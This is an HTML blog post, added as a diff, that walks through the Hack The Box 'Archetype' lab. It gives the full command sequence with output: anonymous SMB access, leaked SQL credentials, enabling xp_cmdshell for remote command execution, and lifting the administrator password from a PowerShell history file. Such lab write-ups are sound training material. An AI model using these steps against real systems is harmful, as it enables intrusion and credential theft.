@@ -1,0 +1,387 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Archetype | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Archetype</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Very Easy</span>
+      <span class="tl-date">Windows</span>
+      <span class="tl-date">26 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> anon SMB → <code>prod.dtsConfig</code> leaks <code>sql_svc</code> creds → MSSQL login as sysadmin → <code>xp_cmdshell</code> RCE → admin password in the PowerShell history → SMB as administrator → root</p>
+</blockquote>
+<h2>Enumeration</h2>
+<pre><code class="language-shell">sudo nmap -A -T5 -sVC  10.129.95.187
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-26 12:56 +0000
+Nmap scan report for 10.129.95.187
+Host is up (0.090s latency).
+Not shown: 995 closed tcp ports (reset)
+PORT     STATE SERVICE      VERSION
+135/tcp  open  msrpc        Microsoft Windows RPC
+139/tcp  open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds Windows Server 2019 Standard 17763 microsoft-ds
+1433/tcp open  ms-sql-s     Microsoft SQL Server 2017 14.00.1000.00; RTM
+| ms-sql-info: 
+|   10.129.95.187:1433: 
+|     Version: 
+|       name: Microsoft SQL Server 2017 RTM
+|       number: 14.00.1000.00
+|       Product: Microsoft SQL Server 2017
+|       Service pack level: RTM
+|       Post-SP patches applied: false
+|_    TCP port: 1433
+| ms-sql-ntlm-info: 
+|   10.129.95.187:1433: 
+|     Target_Name: ARCHETYPE
+|     NetBIOS_Domain_Name: ARCHETYPE
+|     NetBIOS_Computer_Name: ARCHETYPE
+|     DNS_Domain_Name: Archetype
+|     DNS_Computer_Name: Archetype
+|_    Product_Version: 10.0.17763
+| ssl-cert: Subject: commonName=SSL_Self_Signed_Fallback
+| Not valid before: 2026-12-26T12:41:20
+|_Not valid after:  2056-12-26T12:41:20
+|_ssl-date: 2026-12-26T12:57:12+00:00; 0s from scanner time.
+5985/tcp open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+Device type: general purpose
+Running (JUST GUESSING): Microsoft Windows 10|2019|2012|2022|11|2016|7 (96%)
+OS CPE: cpe:/o:microsoft:windows_10 cpe:/o:microsoft:windows_server_2019 cpe:/o:microsoft:windows_server_2012:r2 cpe:/o:microsoft:windows_server_2022 cpe:/o:microsoft:windows_11 cpe:/o:microsoft:windows_server_2016 cpe:/o:microsoft:windows_7::sp1
+Aggressive OS guesses: Microsoft Windows 10 1909 - 2004 (96%), Microsoft Windows Server 2019 (95%), Microsoft Windows Server 2012 R2 (92%), Microsoft Windows Server 2022 (92%), Microsoft Windows 10 1709 - 22H2 (92%), Microsoft Windows 11 24H2 - 25H2 (91%), Microsoft Windows 10 1909 (90%), Microsoft Windows Server 2016 (90%), Microsoft Windows 10 1703 or Windows 11 21H2 - 23H2 (89%), Microsoft Windows 11 24H2 (89%)
+No exact OS matches for host (test conditions non-ideal).
+Network Distance: 2 hops
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-time: 
+|   date: 2026-12-26T12:57:04
+|_  start_date: N/A
+| smb-security-mode: 
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+|_clock-skew: mean: 1h36m00s, deviation: 3h34m41s, median: 0s
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+| smb-os-discovery: 
+|   OS: Windows Server 2019 Standard 17763 (Windows Server 2019 Standard 6.3)
+|   Computer name: Archetype
+|   NetBIOS computer name: ARCHETYPE\x00
+|   Workgroup: WORKGROUP\x00
+|_  System time: 2026-12-26T04:57:05-08:00
+TRACEROUTE (using port 80/tcp)
+HOP RTT      ADDRESS
+1   88.20 ms 10.10.14.1
+2   88.24 ms 10.129.95.187
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 32.44 seconds
+
+</code></pre>
+<pre><code>smbclient -N -L //10.129.95.187                               
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        backups         Disk      
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+Reconnecting with SMB1 for workgroup listing.
+do_connect: Connection to 10.129.95.187 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
+Unable to connect with SMB1 -- no workgroup available
+
+</code></pre>
+<pre><code>└─$ smbclient  //10.129.95.187/backups
+Password for [WORKGROUP\kali]:
+Try &quot;help&quot; to get a list of possible commands.
+smb: \&gt; ls
+  .                                   D        0  Mon Jan 20 12:20:57 2020
+  ..                                  D        0  Mon Jan 20 12:20:57 2020
+  prod.dtsConfig                     AR      609  Mon Jan 20 12:23:02 2020
+
+                5056511 blocks of size 4096. 2617446 blocks available
+smb: \&gt; get prod.dtsConfig
+getting file \prod.dtsConfig of size 609 as prod.dtsConfig (1.7 KiloBytes/sec) (average 1.7 KiloBytes/sec)
+
+
+</code></pre>
+<pre><code>cat prod.dtsConfig                    
+&lt;DTSConfiguration&gt;
+    &lt;DTSConfigurationHeading&gt;
+        &lt;DTSConfigurationFileInfo GeneratedBy=&quot;...&quot; GeneratedFromPackageName=&quot;...&quot; GeneratedFromPackageID=&quot;...&quot; GeneratedDate=&quot;20.1.2019 10:01:34&quot;/&gt;
+    &lt;/DTSConfigurationHeading&gt;
+    &lt;Configuration ConfiguredType=&quot;Property&quot; Path=&quot;\Package.Connections[Destination].Properties[ConnectionString]&quot; ValueType=&quot;String&quot;&gt;
+        &lt;ConfiguredValue&gt;Data Source=.;Password=M3g4c0rp123;User ID=ARCHETYPE\sql_svc;Initial Catalog=Catalog;Provider=SQLNCLI10.1;Persist Security Info=True;Auto Translate=False;&lt;/ConfiguredValue&gt;
+    &lt;/Configuration&gt;
+&lt;/DTSConfiguration&gt;         
+
+</code></pre>
+<pre><code>sudo impacket-mssqlclient ARCHETYPE/sql_svc:'M3g4c0rp123'@10.129.95.187 -windows-auth
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(ARCHETYPE): Line 1: Changed database context to 'master'.
+[*] INFO(ARCHETYPE): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server 2017 RTM (14.0.1000)
+[!] Press help for extra shell commands
+SQL (ARCHETYPE\sql_svc  dbo@master)&gt; 
+
+
+</code></pre>
+<pre><code>use msdb
+ENVCHANGE(DATABASE): Old Value: master, New Value: msdb
+INFO(ARCHETYPE): Line 1: Changed database context to 'msdb'.
+SQL (ARCHETYPE\sql_svc  dbo@msdb)&gt; SELECT name FROM MSDB;
+ERROR(ARCHETYPE): Line 1: Invalid object name 'MSDB'.
+SQL (ARCHETYPE\sql_svc  dbo@msdb)&gt;  SELECT name FROM sys.tables;
+name                                                        
+---------------------------------------------------------   
+systaskids                                                  
+syscachedcredentials                                        
+syscollector_blobs_internal                                 
+syspolicy_system_health_state_internal                      
+sysutility_mi_volumes_stage_internal                        
+syscollector_tsql_query_collector                           
+sysutility_ucp_aggregated_dac_health_internal               
+syspolicy_policy_execution_history_internal                 
+sysutility_mi_cpu_stage_internal                            
+sysmanagement_shared_server_groups_internal                 
+sysssispackages                                             
+syspolicy_policy_execution_history_details_internal         
+sysmanagement_shared_registered_servers_internal            
+sysssispackagefolders                                       
+sysssislog                                                  
+sysutility_ucp_aggregated_mi_health_internal                
+syspolicy_execution_internal                                
+sysutility_mi_smo_stage_internal                            
+sysutility_mi_smo_objects_to_collect_internal               
+sysutility_mi_smo_properties_to_collect_internal            
+syspolicy_configuration_internal                            
+log_shipping_primary_databases                              
+syspolicy_management_facets                                 
+syspolicy_facet_events                                      
+msdb_version                                                
+syscollector_config_store_internal                          
+sysutility_ucp_dac_health_internal                          
+sysmail_profile                                             
+MSdbms                                                      
+log_shipping_primary_secondaries                            
+syspolicy_conditions_internal                               
+MSdbms_datatype                                             
+log_shipping_monitor_primary                                
+log_shipping_monitor_history_detail                         
+sysmail_principalprofile                                    
+log_shipping_monitor_error_detail                           
+MSdbms_map                                                  
+log_shipping_secondary                                      
+sysutility_ucp_supported_object_types_internal              
+log_shipping_secondary_databases                            
+sysmaintplan_subplans                                       
+sysutility_ucp_managed_instances_internal                   
+log_shipping_monitor_secondary                              
+sysmail_account                                             
+log_shipping_monitor_alert                                  
+sysutility_ucp_mi_health_internal                           
+sysdac_instances_internal                                   
+syscollector_collection_sets_internal                       
+sysmaintplan_log                                            
+sysmail_profileaccount                                      
+sysutility_ucp_processing_state_internal                    
+syspolicy_policy_categories_internal                        
+sysdac_history_internal                                     
+MSdbms_datatype_mapping                                     
+sysmaintplan_logdetail                                      
+sysmail_servertype                                          
+syspolicy_object_sets_internal                              
+sysutility_ucp_health_policies_internal                     
+sysmail_server                                              
+sysutility_ucp_filegroups_with_policy_violations_internal   
+sysutility_ucp_policy_check_conditions_internal             
+sysdbmaintplans                                             
+syscollector_collector_types_internal                       
+syspolicy_policies_internal                                 
+sysutility_ucp_policy_target_conditions_internal            
+sysutility_ucp_policy_violations_internal                   
+sysmail_configuration                                       
+sysdbmaintplan_jobs                                         
+sysmail_mailitems                                           
+external_libraries_installed                                
+sysdbmaintplan_databases                                    
+sysutility_ucp_configuration_internal                       
+sysproxies                                                  
+syssubsystems                                               
+syscollector_collection_items_internal                      
+sysdbmaintplan_history                                      
+sysproxysubsystem                                           
+sysproxylogin                                               
+sysutility_ucp_dacs_stub                                    
+sysutility_ucp_volumes_stub                                 
+sqlagent_info                                               
+sysutility_ucp_computers_stub                               
+sysdownloadlist                                             
+sysutility_ucp_smo_servers_stub                             
+sysjobhistory                                               
+sysutility_ucp_databases_stub                               
+sysoriginatingservers                                       
+sysutility_ucp_filegroups_stub                              
+sysutility_ucp_datafiles_stub                               
+dm_hadr_automatic_seeding_history                           
+sysutility_ucp_logfiles_stub                                
+sysutility_ucp_cpu_utilization_stub                         
+autoadmin_task_agents                                       
+sysmail_attachments                                         
+autoadmin_managed_databases                                 
+sysutility_ucp_space_utilization_stub                       
+sysjobs                                                     
+backupmediaset                                              
+autoadmin_task_agent_metadata                               
+sysmail_send_retries                                        
+sysjobservers                                               
+backupmediafamily                                           
+syssessions                                                 
+syscollector_execution_log_internal                         
+smart_backup_files                                          
+sysjobactivity                                              
+backupset                                                   
+sysmail_log                                                 
+autoadmin_system_flags                                      
+sysjobsteps                                                 
+syscollector_execution_stats_internal                       
+autoadmin_master_switch                                     
+backupfilegroup                                             
+sysjobstepslogs                                             
+sysutility_ucp_mi_file_space_health_internal                
+syspolicy_target_sets_internal                              
+backupfile                                                  
+sysmail_query_transfer                                      
+sysschedules                                                
+restorehistory                                              
+syspolicy_target_set_levels_internal                        
+sysmail_attachments_transfer                                
+sysutility_ucp_mi_database_health_internal                  
+restorefile                                                 
+restorefilegroup                                            
+sysjobschedules                                             
+logmarkhistory                                              
+sysutility_ucp_dac_file_space_health_internal               
+sysutility_mi_configuration_internal                        
+suspect_pages                                               
+syscategories                                               
+systargetservers                                            
+log_shipping_primaries                                      
+sysutility_ucp_mi_volume_space_health_internal              
+sysutility_mi_dac_execution_statistics_internal             
+systargetservergroups                                       
+log_shipping_secondaries                                    
+systargetservergroupmembers                                 
+syspolicy_policy_category_subscriptions_internal            
+sysalerts                                                   
+sysutility_ucp_computer_cpu_health_internal                 
+sysutility_mi_session_statistics_internal                   
+sysoperators                                                
+sysnotifications                                            
+sysutility_ucp_snapshot_partitions_internal                 
+SQL (ARCHETYPE\sql_svc  dbo@msdb)&gt; 
+
+
+
+</code></pre>
+<h2>Foothold</h2>
+<pre><code>SQL (ARCHETYPE\sql_svc  dbo@msdb)&gt; SELECT * FROM autoadmin_task_agents; 
+Id   task_assembly_name                           task_assembly_path                                                             className                                                        
+--   ------------------------------------------   ----------------------------------------------------------------------------   --------------------------------------------------------------   
+ 1   Microsoft.SqlAutoAdmin.AutoBackupAgent.dll   b'C:\\Program Files\\Microsoft SQL Server\\MSSQL14.MSSQLSERVER\\MSSQL\\Binn'   b'Microsoft.SqlServer.SmartAdmin.SmartBackupAgent.SmartBackup'   
+SQL (ARCHETYPE\sql_svc  dbo@msdb)&gt; 
+
+
+</code></pre>
+<pre><code>SQL (ARCHETYPE\sql_svc  dbo@master)&gt; SELECT IS_SRVROLEMEMBER('sysadmin');
+
+-   
+1   
+
+
+</code></pre>
+<pre><code>SQL (ARCHETYPE\sql_svc  dbo@master)&gt; EXEC sp_configure 'show advanced options', '1'
+INFO(ARCHETYPE): Line 185: Configuration option 'show advanced options' changed from 0 to 1. Run the RECONFIGURE statement to install.
+SQL (ARCHETYPE\sql_svc  dbo@master)&gt; RECONFIGURE
+SQL (ARCHETYPE\sql_svc  dbo@master)&gt; EXEC sp_configure 'xp_cmdshell', '1' 
+INFO(ARCHETYPE): Line 185: Configuration option 'xp_cmdshell' changed from 0 to 1. Run the RECONFIGURE statement to install.
+SQL (ARCHETYPE\sql_svc  dbo@master)&gt; RECONFIGURE
+
+</code></pre>
+<pre><code>SQL (ARCHETYPE\sql_svc  dbo@master)&gt; xp_cmdshell whoami
+output              
+-----------------   
+archetype\sql_svc   
+NULL                
+SQL (ARCHETYPE\sql_svc  dbo@master)&gt; 
+
+</code></pre>
+<p>SQL (ARCHETYPE\sql_svc  dbo@master)&gt; xp_cmdshell type c:\Users\sql_svc\Desktop\user.txt
+output                             </p>
+<hr />
+<p>[user flag redacted]   </p>
+<h2>Privilege escalation</h2>
+<pre><code>SQL (ARCHETYPE\sql_svc  dbo@master)&gt; EXEC xp_cmdshell 'type &quot;C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt&quot;';
+output                                                                    
+-----------------------------------------------------------------------   
+net.exe use T: \\Archetype\backups /user:administrator MEGACORP_4dm1n!!
+
+</code></pre>
+<pre><code>smbclient  //10.129.95.187/C$ -U administrator
+Password for [WORKGROUP\administrator]:
+Try &quot;help&quot; to get a list of possible commands.
+smb: \&gt; ls
+  backups                             D        0  Mon Jan 20 12:20:57 2020
+  Config.Msi                        DHS        0  Tue Jul 27 11:21:05 2021
+  Documents and Settings          DHSrn        0  Mon Jan 20 06:39:33 2020
+  pagefile.sys                      AHS 402653184  Sat Dec 26 18:52:00 2026
+  PerfLogs                            D        0  Tue Jul 27 10:28:47 2021
+  Program Files                      DR        0  Tue Jul 27 11:20:31 2021
+  Program Files (x86)                 D        0  Tue Jul 27 11:20:09 2021
+  ProgramData                       DHn        0  Tue Jul 27 10:28:47 2021
+  Recovery                         DHSn        0  Mon Jan 20 06:39:33 2020
+  System Volume Information         DHS        0  Mon Jan 20 06:38:58 2020
+  Users                              DR        0  Mon Jan 20 06:39:46 2020
+  Windows                             D        0  Tue Jul 27 11:22:30 2021
+
+smb: \&gt; cd Users\Administrator\Desktop
+smb: \Users\Administrator\Desktop\&gt; get root.txt
+getting file \Users\Administrator\Desktop\root.txt of size 32 as root.txt (0.1 KiloBytes/sec) (average 0.1 KiloBytes/sec)
+
+cat root.txt
+
+
+</code></pre>
+<h2>Where I got stuck</h2>
+<p>I wasted 2 hours checking the <code>Microsoft.SqlAutoAdmin.AutoBackupAgent.dll</code>  a complete waste of time, because I didn't check the easy stuff first.</p>
+<p>After that I remembered I could look at the Windows PowerShell history, so I tried it and, imagine... I found the root password. It was sitting in:</p>
+<p><code>C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></p>
+<p>That's where I found the administrator password  just lying there in a console history file.</p>
+<h2>Lessons learned</h2>
+<ul>
+<li><strong>For me:</strong> I need to start using winPEAS. Doing this by hand was a waste of time  I should lean on tools that quickly find interesting files and creds like this.</li>
+</ul>
+  </article>
+</body>
+</html>
